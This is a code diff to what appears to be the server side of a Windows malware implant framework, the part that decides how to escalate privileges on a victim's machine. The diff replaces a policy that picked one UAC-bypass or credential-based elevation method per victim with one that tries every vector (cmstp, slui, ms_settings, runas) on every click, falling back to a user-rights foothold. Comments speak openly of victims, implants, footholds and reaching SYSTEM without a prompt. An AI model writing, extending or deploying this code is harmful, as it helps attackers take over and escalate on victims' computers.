@@ -102,9 +102,9 @@ class BootModule:
                 return {"status": "error", "message": "victim_id (int) required"}
             vec = str(p.get("vector", ""))
             if vec not in ("cmstp", "slui", "ms_settings", "direct", "standard",
-                           "runas", "none", "auto"):
+                           "runas", "trial", "none", "auto"):
                 return {"status": "error",
-                        "message": f"vector must be cmstp|slui|ms_settings|direct|standard|runas|none|auto, got {vec!r}"}
+                        "message": f"vector must be cmstp|slui|ms_settings|direct|standard|runas|trial|none|auto, got {vec!r}"}
             cred_label = str(p.get("cred") or "").strip() or None
             if vec == "runas":
                 with _CREDS_LOCK:
@@ -357,23 +357,14 @@ class ClientHandler(threading.Thread):
             except Exception as exc:
                 log.warning("boot matrix assess failed: %s", exc)
                 auto, regime = "none", "matrix_error"
-        if regime == "not_admin":
-            # Policy: a standard victim STILL gets a working foothold.
-            # If the operator has registered credentials, doctrine says
-            # SPEND THEM AT CLICK TIME (T1078 runas): the implant wakes
-            # up an admin, and its auto-chain carries it on to SYSTEM.
-            with _CREDS_LOCK:
-                has_creds = bool(_CREDS)
-            auto = "runas" if has_creds else "standard"
-        elif regime in ("already_elevated", "uac_disabled"):
-            # Nothing to bypass — the rights are already there. Install and
-            # spawn directly: the agent comes up at FULL rights the second
-            # the victim clicks, no prompt anywhere.
-            auto = "direct"
-        elif regime == "administrator_protection":
-            # AP=2 kills auto-elevation PoCs, not the foothold: deliver at
-            # user rights now; elevation is a separate deliberate decision.
-            auto = "standard"
+        # NO USER-TYPE POLICY: every check-in auto-decides "trial". The
+        # implant attempts EVERY elevation vector on EVERY click (silent →
+        # visible → user-rights foothold fallback) and receipts whichever
+        # one VERIFIED. The matrix verdict/regime above stays computed —
+        # as operator CONTEXT only, never as a skip decision. runas (which
+        # needs a vault credential) remains an explicit operator/SENTINEL
+        # answer, never automatic.
+        auto = "trial"
         with _BOOT_LOCK:
             vid = next(_BOOT_SEQ)
             entry = {"event": threading.Event(), "operator": None,
